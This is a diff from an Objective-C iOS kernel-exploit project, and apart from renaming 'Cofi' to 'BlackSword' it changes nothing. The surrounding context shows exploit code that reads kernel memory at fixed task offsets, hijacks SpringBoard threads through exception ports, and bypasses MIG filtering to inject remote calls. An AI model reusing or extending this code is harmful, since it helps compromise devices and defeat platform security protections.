@@ -1,6 +1,6 @@
 //
 //  remote_call.m
-//  Cofi
+//  BlackSword
 //
 //  Created by seo on 3/29/26.
 //
@@ -31,7 +31,7 @@
 #import "../kexploit/kutils.h"
 #import "../kexploit/xpaci.h"// xnu-8796 (iOS 16.x) task-side threads queue head offset (KeepSword lara,
 // device-proven on 16.x). 17+ uses off_task_threads_next as before.
-extern bool gCofiIOSBelow17;
+extern bool gBlackSwordIOSBelow17;
 
 extern bool gIsPACSupported;
 extern kern_return_t mach_vm_deallocate(task_t task, mach_vm_address_t address, mach_vm_size_t size);
@@ -1330,7 +1330,7 @@ void abandon_remote_call_internal(void) {
     // Skip every SB-side IPC. Caller has decided that the remote task is dead
     // (typically SpringBoard finished a respawn). Touching the dead trojan
     // would hang for the call timeout. Local resources still need releasing.
-    if (gCofiIOSBelow17) rc16_restore_exception_actions();
+    if (gBlackSwordIOSBelow17) rc16_restore_exception_actions();
     destroy_exception_port(g_RC_firstExceptionPort);
     destroy_exception_port(g_RC_secondExceptionPort);
     if (g_RC_dummyThread) pthread_cancel(g_RC_dummyThread);
@@ -1495,7 +1495,7 @@ struct VMShmem *get_shmem_for_page(uint64_t pageAddr)
     struct VMShmem *cached = get_shmem_from_cache(pageAddr);
     if (cached) return cached;
     // fix18: a stale/zero channel map must fail the read gracefully, never
-    // feed garbage into the kernel vm walk (guard-panicked Cofi at 15:49).
+    // feed garbage into the kernel vm walk (guard-panicked BlackSword at 15:49).
     if (!g_RC_vmMap || !is_kaddr_valid(g_RC_vmMap)) return NULL;
 
     struct VMShmem newShmem = vm_map_remote_page(g_RC_vmMap, pageAddr);
@@ -1665,7 +1665,7 @@ uint64_t retry_first_thread(bool useMigFilterBypass) {
     if (useMigFilterBypass)
         mig_bypass_resume();
 
-    return gCofiIOSBelow17
+    return gBlackSwordIOSBelow17
         ? kread64(g_RC_taskAddr + 0x58)
         : kread64(g_RC_taskAddr + off_task_threads_next);
 }
@@ -1874,7 +1874,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     // xnu-8796 (iOS 16.x): the task-side threads queue HEAD sits at task+0x58
     // (KeepSword lara rc_ios16_task_threads_head_offset, 16-proven); the
     // off_task_threads_next value on 16.x is the THREAD-side queue link (0x350).
-    uint64_t firstThread = gCofiIOSBelow17
+    uint64_t firstThread = gBlackSwordIOSBelow17
         ? kread64(g_RC_taskAddr + 0x58)
         : kread64(g_RC_taskAddr + off_task_threads_next);
     if (!firstThread || !is_kaddr_valid(firstThread)) {
@@ -1906,7 +1906,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         }
 
         if (task == g_RC_taskAddr) {
-            bool portInstalled = gCofiIOSBelow17
+            bool portInstalled = gBlackSwordIOSBelow17
                 ? set_exception_port_on_thread_ios16(g_RC_firstExceptionPort, currThread, useMigFilterBypass)
                 : set_exception_port_on_thread(g_RC_firstExceptionPort, currThread, useMigFilterBypass);
             if (!portInstalled) {
@@ -1930,7 +1930,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                     }
                     uint64_t nextAfterInjectFail = kread64(currThread + off_thread_task_threads_next);
                     if (nextAfterInjectFail && is_kaddr_valid(nextAfterInjectFail) &&
-                        !(gCofiIOSBelow17 && nextAfterInjectFail == g_RC_taskAddr + 0x58)) {
+                        !(gBlackSwordIOSBelow17 && nextAfterInjectFail == g_RC_taskAddr + 0x58)) {
                         printf("[%s:%d] advancing to next thread %#llx after guard-inject failure\n",
                                __FUNCTION__, __LINE__, (unsigned long long)nextAfterInjectFail);
                         currThread = nextAfterInjectFail;
@@ -1979,7 +1979,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     // fix9: on 16.x the task.threads list is circular — the last entry's
     // next points back at the queue HEAD (task+0x58), not NULL. Stop there
     // instead of misreading the head as a thread (lara rc_ios16_is_task_thread_head).
-        if (gCofiIOSBelow17 && next == g_RC_taskAddr + 0x58) {
+        if (gBlackSwordIOSBelow17 && next == g_RC_taskAddr + 0x58) {
             RC_DEBUG("[%s:%d] reached task threads head — end of 16.x list\n", __FUNCTION__, __LINE__);
             break;
         }
@@ -2007,7 +2007,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     if(!wait_exception(firstExceptionPort, &exc, firstExceptionTimeoutMS, false)) {
         printf("[%s:%d] Failed to receive first exception within %dms\n",
                __FUNCTION__, __LINE__, firstExceptionTimeoutMS);
-        if (gCofiIOSBelow17) rc16_restore_exception_actions();
+        if (gBlackSwordIOSBelow17) rc16_restore_exception_actions();
         for (NSNumber *thread in g_RC_threadList) {
             clear_guard_exception(thread.unsignedLongLongValue);
         }
